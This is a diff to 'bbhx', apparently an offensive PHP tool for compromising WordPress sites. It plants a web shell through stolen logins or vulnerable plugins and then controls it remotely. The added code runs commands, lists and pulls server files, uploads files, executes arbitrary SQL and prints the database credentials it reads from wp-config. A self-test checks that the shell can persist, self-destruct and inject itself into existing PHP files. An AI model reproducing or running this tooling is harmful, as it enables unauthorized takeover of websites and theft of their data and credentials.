@@ -190,15 +190,28 @@ function cmd_shell(Http $h, array $opts) {
     ok($shell['url']);
     say(col('   type : ', 'br'), $shell['type'], 'w');
     if (!empty($shell['user'])) say(col('   user : ', 'br'), $shell['user'], 'w');
+    $si = shell_quick_info($h, $shell['url']);
+    if ($si) {
+        say(col('   info : ', 'br'), 'PHP ' . ($si['php'] ?? '?') . ' | ' . ($si['user'] ?? '?') . ' | WP ' . (($si['wp_version'] ?? '') ?: '?') . ' | ' . ($si['sapi'] ?? '?'), 'w');
+        record('shell_info', $si);
+    }
     dim('pakai: ' . $shell['url'] . '?bbhx=<command>');
+    dim('panel: ' . shell_url_action($shell['url'], 'panel'));
+    dim('info : ' . shell_url_action($shell['url'], 'info'));
     dim('atau : php bbhx.php -u ' . $h->base . ' cmd --cmd "whoami"');
     record('shell', $shell);
 }
 
-function cmd_cmd(Http $h, array $opts) {
-    global $G;
-    if ($opts['cmd'] === null || $opts['cmd'] === '') { bad('pakai --cmd "<command>"'); exit(1); }
-    $shellUrl = $opts['shell_url'];
+/** info singkat shell v2 (null kalau shell lama / bukan JSON). */
+function shell_quick_info(Http $h, $shellUrl) {
+    $r = $h->request(shell_url_action($shellUrl, 'info'));
+    $j = json_decode($r['body'], true);
+    return (is_array($j) && !empty($j['ok']) && isset($j['info']['php'])) ? $j['info'] : null;
+}
+
+/** shell URL dari --shell-url / state (verify) / acquire. */
+function shell_resolve(Http $h, array $opts) {
+    $shellUrl = $opts['shell_url'] ?? null;
     if (!$shellUrl) {
         $st = load_state($h->base);
         $shellUrl = $st['shell']['url'] ?? null;
@@ -208,15 +221,23 @@ function cmd_cmd(Http $h, array $opts) {
         warn('belum ada shell -> cari dulu...');
         $recon = gather_recon($h);
         $shell = acquire_shell($h, $opts, $recon);
-        if (!$shell) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); exit(1); }
+        if (!$shell) return null;
         $shellUrl = $shell['url'];
     }
+    return $shellUrl;
+}
+
+function cmd_cmd(Http $h, array $opts) {
+    global $G;
+    if ($opts['cmd'] === null || $opts['cmd'] === '') { bad('pakai --cmd "<command>"'); exit(1); }
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); exit(1); }
     head('CMD: ' . $opts['cmd']);
-    info('via ' . $shellUrl);
-    $r = $h->request($shellUrl . (has($shellUrl, '?') ? '&' : '?') . 'bbhx=' . urlencode($opts['cmd']));
+    info('via ' . $shellUrl . (!empty($opts['cwd']) ? ' (cwd ' . $opts['cwd'] . ')' : ''));
+    $r = $h->request($shellUrl . (has($shellUrl, '?') ? '&' : '?') . 'bbhx=' . urlencode($opts['cmd']) . (!empty($opts['cwd']) ? '&cwd=' . urlencode($opts['cwd']) : ''));
     if ($r['code'] !== 200) bad('shell merespons code ' . $r['code']);
     if (!$G['json']) fwrite(STDOUT, rtrim($r['body']) . PHP_EOL);
-    record('cmd', ['cmd' => $opts['cmd'], 'shell' => $shellUrl, 'output' => $r['body']]);
+    record('cmd', ['cmd' => $opts['cmd'], 'cwd' => $opts['cwd'], 'shell' => $shellUrl, 'output' => $r['body']]);
 }
 
 function cmd_exploit(Http $h, array $opts) {
@@ -226,8 +247,188 @@ function cmd_exploit(Http $h, array $opts) {
     if (!$shell) { bad('shell belum dapat'); record('shell', null); exit(1); }
     head('SHELL OK');
     ok($shell['url'] . '  [' . $shell['type'] . ']');
+    $si = shell_quick_info($h, $shell['url']);
+    if ($si) {
+        say(col('   info : ', 'br'), 'PHP ' . ($si['php'] ?? '?') . ' | ' . ($si['user'] ?? '?') . ' | WP ' . (($si['wp_version'] ?? '') ?: '?') . ' | ' . ($si['sapi'] ?? '?'), 'w');
+        record('shell_info', $si);
+    }
     dim('pakai: ' . $shell['url'] . '?bbhx=<command>');
+    dim('panel: ' . shell_url_action($shell['url'], 'panel'));
     record('shell', $shell);
+}
+
+/** tabel teks rata kolom (string dipotong maks $clip). */
+function print_table_rows(array $cols, array $rows, array $clip = []) {
+    global $G;
+    if ($G['json']) return;
+    $w = [];
+    foreach ($cols as $i => $c) $w[$i] = strlen((string) $c);
+    $norm = [];
+    foreach ($rows as $r) {
+        $nr = [];
+        foreach ($cols as $i => $c) {
+            $v = isset($r[$i]) ? (string) $r[$i] : '';
+            $v = str_replace(["\r", "\n"], ' ', $v);
+            $lim = $clip[$i] ?? 48;
+            if (strlen($v) > $lim) $v = substr($v, 0, $lim - 1) . '~';
+            $nr[$i] = $v;
+            $l = strlen($v);
+            if ($l > $w[$i]) $w[$i] = $l;
+        }
+        $norm[] = $nr;
+    }
+    $line = function ($r) use ($cols, $w) {
+        $s = '';
+        foreach ($cols as $i => $c) $s .= str_pad((string) ($r[$i] ?? ''), $w[$i]) . '  ';
+        return rtrim($s);
+    };
+    fwrite(STDOUT, col($line($cols), 'B') . PHP_EOL);
+    foreach ($norm as $nr) fwrite(STDOUT, $line($nr) . PHP_EOL);
+}
+
+function cmd_panel(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('panel', null); exit(1); }
+    $panel = shell_url_action($shellUrl, 'panel');
+    $r = $h->request($panel);
+    $up = $r['code'] === 200 && has($r['body'], 'bbhx panel') && has($r['body'], 'bbhx=cmd');
+    head('PANEL');
+    if ($up) ok('panel aktif: ' . $panel);
+    else {
+        warn('panel tidak merespons seperti shell v2 (code ' . $r['code'] . ') — shell lama?');
+        dim('pasang ulang shell v2: action shell / exploit');
+    }
+    dim('tab: terminal (cmd), files (ls/read/write/upload/download/rm/mkdir/rename/chmod), database (sql), PHP (php), info');
+    record('panel', ['url' => $panel, 'ok' => $up]);
+}
+
+function cmd_info(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('shell_info', null); exit(1); }
+    $r = $h->request(shell_url_action($shellUrl, 'info'));
+    $j = json_decode($r['body'], true);
+    if (!is_array($j) || empty($j['ok']) || !isset($j['info'])) {
+        bad('info gagal (code ' . $r['code'] . '): ' . substr(trim($r['body']), 0, 160));
+        dim('shell lama (sebelum v2)? pasang ulang: action shell / exploit');
+        record('shell_info', null);
+        exit(1);
+    }
+    $i = $j['info'];
+    head('SHELL INFO');
+    ok('shell: ' . $shellUrl);
+    say(col('   php      : ', 'br'), ($i['php'] ?? '?') . ' (' . ($i['sapi'] ?? '?') . ') — ' . ($i['os'] ?? '?') . ' | ' . ($i['uname'] ?? ''), 'w');
+    say(col('   user     : ', 'br'), ($i['user'] ?? '?') . ' | cwd ' . ($i['cwd'] ?? '?'), 'w');
+    say(col('   server   : ', 'br'), ($i['server'] ?? '?') . ' | doc_root ' . ($i['doc_root'] ?? '?'), 'w');
+    say(col('   self     : ', 'br'), ($i['self'] ?? '?') . ' -> ' . ($i['self_url'] ?? '?'), 'w');
+    $ext = [];
+    foreach ((array) ($i['ext'] ?? []) as $k => $v) if ($v) $ext[] = $k;
+    say(col('   ext      : ', 'br'), implode(', ', $ext) . ' | disable_functions=' . (($i['disable_functions'] ?? '') !== '' ? $i['disable_functions'] : '(kosong)'), 'w');
+    if (!empty($i['open_basedir'])) warn('open_basedir: ' . $i['open_basedir']);
+    say(col('   limits   : ', 'br'), 'memory ' . ($i['memory_limit'] ?? '?') . ' | max_exec ' . ($i['max_execution_time'] ?? '?') . ' | upload ' . ($i['upload_max_filesize'] ?? '?') . ' | post ' . ($i['post_max_size'] ?? '?'), 'w');
+    if (!empty($i['free_space'])) dim('disk free ' . round($i['free_space'] / 1073741824, 2) . ' GB / ' . round(((float) ($i['total_space'] ?? 0)) / 1073741824, 2) . ' GB');
+    if (!empty($i['wp_version']) || !empty($i['db_name'])) {
+        say(col('   wordpress: ', 'br'), 'WP ' . (($i['wp_version'] ?? '') ?: '?') . ' | prefix ' . (($i['table_prefix'] ?? '') ?: '?') . ' | ' . ($i['wp_config'] ?? ''), 'w');
+        say(col('   database : ', 'br'), ($i['db_name'] ?? '?') . ' @ ' . ($i['db_host'] ?? '?') . ' user=' . ($i['db_user'] ?? '?') . ' pass=' . ($i['db_pass'] ?? '?'), 'w');
+    } else {
+        warn('wp-config.php tidak ketemu dari shell (di luar doc_root?)');
+    }
+    record('shell_info', $i);
+}
+
+function cmd_ls(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('ls', null); exit(1); }
+    $r = $h->request(shell_url_action($shellUrl, 'ls', ['d' => $opts['dir']]));
+    $j = json_decode($r['body'], true);
+    if (!is_array($j) || empty($j['ok'])) {
+        bad('ls gagal (code ' . $r['code'] . '): ' . (is_array($j) && isset($j['error']) ? $j['error'] : substr(trim($r['body']), 0, 160)));
+        record('ls', null);
+        exit(1);
+    }
+    head('LS ' . $j['dir']);
+    $rows = [];
+    foreach ((array) $j['items'] as $it) {
+        $rows[] = [
+            ($it['type'] === 'dir' ? '[D] ' : '    ') . $it['name'],
+            $it['type'] === 'dir' ? '' : (string) $it['size'],
+            !empty($it['mtime']) ? date('Y-m-d H:i', (int) $it['mtime']) : '',
+            $it['perm'], !empty($it['writable']) ? 'w' : '-',
+        ];
+    }
+    print_table_rows(['NAME', 'SIZE', 'MTIME', 'PERM', 'W'], $rows, [0 => 60]);
+    dim(count($rows) . ' item(s), parent: ' . (($j['parent'] ?? '') !== '' ? $j['parent'] : '-'));
+    record('ls', $j);
+}
+
+function cmd_pull(Http $h, array $opts) {
+    $remote = $opts['remote'];
+    if ($remote === null || $remote === '') { bad('pakai --remote <path file remote> [--out FILE]'); exit(1); }
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); exit(1); }
+    $out = ($opts['out'] !== null && $opts['out'] !== '') ? $opts['out'] : basename(str_replace('\\', '/', $remote));
+    $r = $h->request(shell_url_action($shellUrl, 'download', ['f' => $remote]));
+    if ($r['code'] !== 200) { bad('download gagal (code ' . $r['code'] . '): ' . substr(trim($r['body']), 0, 160)); record('pull', null); exit(1); }
+    if (starts_with(ltrim($r['body']), '{')) {
+        $jt = json_decode($r['body'], true);
+        if (is_array($jt) && array_key_exists('ok', $jt) && empty($jt['ok'])) {
+            bad('download gagal: ' . ($jt['error'] ?? '?')); record('pull', null); exit(1);
+        }
+    }
+    $dir = dirname($out);
+    if ($dir !== '' && $dir !== '.' && !is_dir($dir)) @mkdir($dir, 0755, true);
+    $n = @file_put_contents($out, $r['body']);
+    if ($n === false) { bad('gagal tulis lokal: ' . $out); record('pull', null); exit(1); }
+    head('PULL OK');
+    ok($remote . ' -> ' . $out . ' (' . $n . ' bytes)');
+    record('pull', ['remote' => $remote, 'local' => $out, 'bytes' => $n]);
+}
+
+function cmd_push(Http $h, array $opts) {
+    global $G;
+    $local = $opts['local'];
+    if ($local === null || $local === '') { bad('pakai --local <file> [--remote PATH]'); exit(1); }
+    if (!is_file($local)) { bad('file lokal tidak ada: ' . $local); exit(1); }
+    $remote = ($opts['remote'] !== null && $opts['remote'] !== '') ? $opts['remote'] : basename($local);
+    $dir = ''; $name = $remote;
+    if (strpos($remote, '/') !== false || strpos($remote, '\\') !== false) { $dir = dirname($remote); $name = basename($remote); }
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); exit(1); }
+    $r = $h->request(shell_url_action($shellUrl, 'upload', ['d' => $dir, 'name' => $name]), null, ['file' => new CURLFile($local, 'application/octet-stream', $name)]);
+    $j = json_decode($r['body'], true);
+    if (!is_array($j) || empty($j['ok'])) {
+        bad('upload gagal (code ' . $r['code'] . '): ' . (is_array($j) && isset($j['error']) ? $j['error'] : substr(trim($r['body']), 0, 160)));
+        dim('push butuh shell v2 (upload multipart); shell lama -> pasang ulang / pakai write base64');
+        record('push', null);
+        exit(1);
+    }
+    head('PUSH OK');
+    ok($local . ' -> ' . $j['path'] . ' (' . ($j['size'] ?? '?') . ' bytes)');
+    record('push', ['local' => $local, 'remote' => $j['path'], 'bytes' => $j['size'] ?? null]);
+}
+
+function cmd_sql(Http $h, array $opts) {
+    global $G;
+    $q = $opts['sql'];
+    if ($q === null || trim($q) === '') { bad('pakai --sql "SELECT ..."'); exit(1); }
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); exit(1); }
+    $r = $h->request(shell_url_action($shellUrl, 'sql'), ['q' => $q]);
+    $j = json_decode($r['body'], true);
+    if (!is_array($j)) {
+        bad('respons bukan JSON (code ' . $r['code'] . '): ' . substr(trim($r['body']), 0, 160));
+        dim('sql butuh shell v2; shell lama -> pasang ulang: action shell / exploit');
+        record('sql', null);
+        exit(1);
+    }
+    if (empty($j['ok'])) { bad('SQL error: ' . ($j['error'] ?? '?')); record('sql', $j); return; }
+    head('SQL: ' . $q);
+    if (($j['type'] ?? '') === 'exec') {
+        ok('OK — ' . ($j['affected'] ?? 0) . ' row(s) affected, insert_id=' . ($j['insert_id'] ?? 0));
+    } else {
+        print_table_rows((array) ($j['columns'] ?? []), (array) ($j['rows'] ?? []), []);
+        dim(($j['count'] ?? 0) . ' row(s)' . (!empty($j['truncated']) ? ' (dipotong 2000)' : ''));
+    }
+    record('sql', ['query' => $q, 'result' => $j]);
 }
 
 function cmd_selftest() {
@@ -278,6 +479,50 @@ function cmd_selftest() {
         } else { $okZip = false; }
     }
     $okZip ? ok('plugin_zip_file OK (' . filesize($pz) . ' bytes, lint bersih)') : bad('plugin_zip_file');
+    // 6b) shell v2: penanda payload, helper URL, inject_snippet, runtime info+panel
+    $sc = shell_code();
+    $okScV2 = has($sc, "if (\$act === 'panel')") && has($sc, 'function bbhx_s_exec(') && has($sc, "if (\$act === 'sql')")
+        && has($sc, "if (\$act === 'persist')") && has($sc, "if (\$act === 'selfdestruct')")
+        && has($sc, 'proc_open') && has($sc, '<title>bbhx panel</title>');
+    $okScV2 ? ok('shell_code v2 OK (panel, exec multi-fallback, ls/find/read/write/upload/rm, sql, php, persist, selfdestruct)')
+        : bad('shell_code v2: penanda payload hilang');
+    $okUrlAct = shell_url_action('http://x/s.php', 'sql', ['q' => 'SELECT 1', 'x' => '']) === 'http://x/s.php?bbhx=sql&q=SELECT+1'
+        && shell_url_action('http://x/s.php?a=1', 'panel') === 'http://x/s.php?a=1&bbhx=panel';
+    $okUrlAct ? ok('shell_url_action OK (query builder ? / &)') : bad('shell_url_action salah');
+    $snip = editor_inline_snippet();
+    $inj1 = inject_snippet("<?php\ndeclare(strict_types=1);\nfunction bbhx_keep_me() {}\n");
+    $inj2 = inject_snippet("no php tag here");
+    $okInj = starts_with($snip, "\n") && !has($snip, '<?php') && has($snip, 'function bbhx_s_exec(')
+        && starts_with($inj1, "<?php\ndeclare(strict_types=1);") && has($inj1, 'function bbhx_s_exec(') && has($inj1, 'function bbhx_keep_me()')
+        && has($inj2, "no php tag here\n<?php") && has($inj2, 'function bbhx_s_exec(');
+    foreach ([$inj1, $inj2] as $k => $injCode) {
+        if (!$okInj) break;
+        $fi = $f . 'inj' . $k;
+        file_put_contents($fi, $injCode);
+        $oi = []; $rci = 1;
+        exec(escapeshellarg(PHP_BINARY) . ' -l ' . escapeshellarg($fi) . ' 2>&1', $oi, $rci);
+        if ($rci !== 0) { $okInj = false; bad('inject_snippet lint: ' . implode("\n", $oi)); }
+        @unlink($fi);
+    }
+    $okInj ? ok('inject_snippet OK (setelah declare, file tanpa <?php, lint bersih)') : bad('inject_snippet / editor_inline_snippet');
+    $tmpPayload = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_selftest_payload.php';
+    $run = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_selftest_run.php';
+    file_put_contents($tmpPayload, $sc);
+    $mkRun = function ($get) use ($run, $tmpPayload) {
+        file_put_contents($run, '<?php $_GET = ' . var_export($get, true) . '; include ' . var_export($tmpPayload, true) . ';');
+    };
+    $mkRun(['bbhx' => 'info']);
+    $oI = []; $rcI = 1;
+    exec(escapeshellarg(PHP_BINARY) . ' ' . escapeshellarg($run) . ' 2>&1', $oI, $rcI);
+    $ji = json_decode(implode("\n", $oI), true);
+    $mkRun(['bbhx' => 'panel']);
+    $oP = []; $rcP = 1;
+    exec(escapeshellarg(PHP_BINARY) . ' ' . escapeshellarg($run) . ' 2>&1', $oP, $rcP);
+    $ht = implode("\n", $oP);
+    $okRunV2 = is_array($ji) && !empty($ji['ok']) && ($ji['info']['php'] ?? '') === PHP_VERSION
+        && isset($ji['info']['disable_functions']) && $rcP === 0 && has($ht, '<title>bbhx panel</title>') && has($ht, 'bbhx=sql');
+    $okRunV2 ? ok('shell v2 runtime OK (info JSON + panel HTML)') : bad('shell v2 runtime: ' . substr(implode("\n", $oI), 0, 160));
+    @unlink($run); @unlink($tmpPayload);
     // 7) revslider zip: cuma 1 entry revslider/<shell>
     $rz = revslider_zip_file('bbhx.php');
     $okRz = $rz && is_file($rz);
